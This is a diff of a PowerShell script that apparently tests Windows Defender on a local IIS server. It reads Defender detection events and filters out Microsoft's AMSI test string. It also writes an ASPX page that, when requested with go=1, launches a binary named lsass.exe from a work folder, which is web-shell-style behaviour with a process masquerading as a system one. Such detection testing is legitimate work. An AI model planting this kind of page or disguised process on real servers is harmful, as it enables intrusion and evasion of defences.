@@ -17,7 +17,7 @@ function Tail($Text, $Lines = 12) { ($Text -split "`n" | Select-Object -Last $Li
 $appcmd = "$env:windir\System32\inetsrv\appcmd.exe"
 function Codes { (8081, 8082 | ForEach-Object { "$_=$(& curl.exe -s --connect-timeout 2 -m 60 -o NUL -w '%{http_code}' "http://127.0.0.1:$_/who.aspx")" }) -join ' ' }
 function Conf { (Get-FileHash C:\sites\shop\web.config).Hash }
-function Events($Since) { @(Get-WinEvent -FilterHashtable @{ LogName = 'Microsoft-Windows-Windows Defender/Operational'; Id = 1121, 1122, 1116, 1117; StartTime = $Since } -ErrorAction SilentlyContinue | ForEach-Object { "$($_.TimeCreated.ToString('HH:mm:ss')) $($_.Id) $(($_.Message -replace '\s+', ' ') -replace '^.*?(ID: |Name: )', '$1')" }) }
+function Events($Since) { @(Get-WinEvent -FilterHashtable @{ LogName = 'Microsoft-Windows-Windows Defender/Operational'; Id = 1121, 1122, 1116, 1117; StartTime = $Since } -ErrorAction SilentlyContinue | ForEach-Object { "$($_.TimeCreated.ToString('HH:mm:ss')) $($_.Id) $(($_.Message -replace '\s+', ' ') -replace '^.*?(ID: |Name: )', '$1')" } | Where-Object { $_ -notmatch 'MpTest!amsi' }) }      # that one is Microsoft's own test text, from the step before
 function Sites {
     "installed: $((Install-WindowsFeature Web-Server, Web-Asp-Net45, Web-Scripting-Tools, Web-Http-Logging).ExitCode)"; Start-Service W3SVC
     $aspx = '<%@ Page Language="C#" %><script runat="server">void Page_Load(object s, EventArgs e) { if (Request["go"] == "1") { System.Diagnostics.Process.Start("cmd.exe", "/c start /b C:\\work\\lsass.exe -n 900 127.0.0.1"); System.Diagnostics.Process.Start("C:\\work\\lsass.exe", "-n 901 127.0.0.1"); } Response.Write("this page runs"); }</script>'
